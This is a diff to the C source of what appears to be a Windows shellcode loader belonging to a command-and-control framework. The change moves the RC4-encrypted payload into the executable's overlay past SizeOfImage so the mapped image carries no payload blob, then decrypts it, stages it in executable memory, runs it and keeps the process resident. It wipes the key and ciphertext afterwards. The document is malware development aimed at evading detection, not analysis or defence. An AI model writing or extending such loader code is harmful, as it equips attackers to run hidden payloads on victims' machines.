@@ -9,10 +9,13 @@
  * the allocation, protection, mapping, and close calls below run through the
  * shared resolver instead of the imported kernel32 wrappers.
  *
- * The embedded blob is RC4-encrypted at rest. This file decrypts it, stages it
- * in a private allocation or a file-backed section view, marks it executable,
- * and calls the entry. The process stays resident after the call so a payload
- * that returns from its first thread cannot be torn down by the host exiting.
+ * The shellcode is RC4-encrypted at rest and appended to the executable past
+ * SizeOfImage, so the mapped sections carry no payload blob; a DLL container
+ * that may be mapped from memory embeds the ciphertext instead. This file
+ * reads whichever the build produced, decrypts it, stages it in a private
+ * allocation or a file-backed section view, marks it executable, and calls the
+ * entry. The process stays resident after the call so a payload that returns
+ * from its first thread cannot be torn down by the host exiting.
  */
 #include <windows.h>
 #include <winsock2.h>
@@ -25,15 +28,17 @@
 #include "api.h"
 #include "config.h"
 #include "ntsys.h"
+#include "stage_data.h"
 #include "util/rc4.h"
 #include "winapi.h"
+#ifndef STAGED_PAYLOAD_EMBEDDED
+#include "overlay_read.h"
+#endif
 
 #if !defined(SELF_LOAD) || !defined(STAGED_LOADER_SELF)
 #error "selfload.c requires SELF_LOAD and STAGED_LOADER_SELF"
 #endif
 
-extern const unsigned char staged_loader_payload_start[];
-extern const unsigned char staged_loader_payload_end[];
 extern const unsigned char staged_loader_key_start[];
 extern const unsigned char staged_loader_key_end[];
 
@@ -103,25 +108,43 @@ static int self_protect_rx(void *base, size_t size) {
 }
 
 static int run_payload(void) {
-  const size_t enc_len =
-      (size_t)(staged_loader_payload_end - staged_loader_payload_start);
   const size_t key_len =
       (size_t)(staged_loader_key_end - staged_loader_key_start);
+  unsigned char *cipher = NULL;
+  size_t cipher_len = 0;
   unsigned char *plain = NULL;
   size_t plain_len = 0;
   void *image = NULL;
 
-  if (rc4_decrypt_alloc(staged_loader_payload_start, enc_len,
-                        staged_loader_key_start, key_len, &plain,
-                        &plain_len) != 0) {
+#ifdef STAGED_PAYLOAD_EMBEDDED
+  cipher = (unsigned char *)staged_loader_payload_start;
+  cipher_len =
+      (size_t)(staged_loader_payload_end - staged_loader_payload_start);
+#else
+  if (overlay_read_payload(&cipher, &cipher_len) != 0) {
     erase_bytes(staged_loader_key_start, key_len);
-    erase_bytes(staged_loader_payload_start, enc_len);
     return 1;
   }
-  /* The plaintext copy exists; the embedded ciphertext and key are no longer
-   * needed. */
+#endif
+  if (rc4_decrypt_alloc(cipher, cipher_len, staged_loader_key_start, key_len,
+                        &plain, &plain_len) != 0) {
+#ifdef STAGED_PAYLOAD_EMBEDDED
+    erase_bytes(cipher, cipher_len);
+#else
+    SecureZeroMemory(cipher, cipher_len);
+    c2_win_free(cipher);
+#endif
+    erase_bytes(staged_loader_key_start, key_len);
+    return 1;
+  }
+  /* The plaintext copy exists; the ciphertext and key are no longer needed. */
+#ifdef STAGED_PAYLOAD_EMBEDDED
+  erase_bytes(cipher, cipher_len);
+#else
+  SecureZeroMemory(cipher, cipher_len);
+  c2_win_free(cipher);
+#endif
   erase_bytes(staged_loader_key_start, key_len);
-  erase_bytes(staged_loader_payload_start, enc_len);
   image = self_alloc(plain_len);
   if (image == NULL) {
     SecureZeroMemory(plain, plain_len);
